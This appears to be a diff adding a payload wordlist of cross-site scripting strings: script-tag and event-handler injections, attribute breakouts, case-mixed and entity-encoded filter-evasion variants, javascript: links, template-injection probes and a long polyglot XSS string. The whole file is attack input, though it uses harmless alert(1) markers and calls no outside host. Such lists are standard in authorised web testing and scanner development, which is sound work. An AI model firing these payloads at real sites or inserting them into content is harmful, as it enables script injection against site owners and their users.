@@ -1,0 +1,23 @@
+"><script>alert(1)</script>
+<script>alert(1)</script>
+<img src=x onerror=alert(1)>
+<svg/onload=alert(1)>
+" onmouseover="alert(1)
+" autofocus onfocus=alert(1) x="
+' onmouseover='alert(1)
+"><img src=x onerror=alert(1)>
+';alert(1)//
+\';alert(1)//
+</script><script>alert(1)</script>
+"-alert(1)-"
+<ScRiPt>alert(1)</sCrIpT>
+<IMG SRC=x OnErRoR=alert(1)>
+<img src=x onerror=&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41;>
+<svg onload=alert&#40;1&#41;>
+<a/href=javascript:alert(1)>click
+<details/open/ontoggle=alert(1)>
+<body/onpageshow=alert(1)>
+{{7*7}}
+${7*7}
+<%= 7*7 %>
+jaVasCript:/*-/*`/*`/*'/*\"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>,\x3e
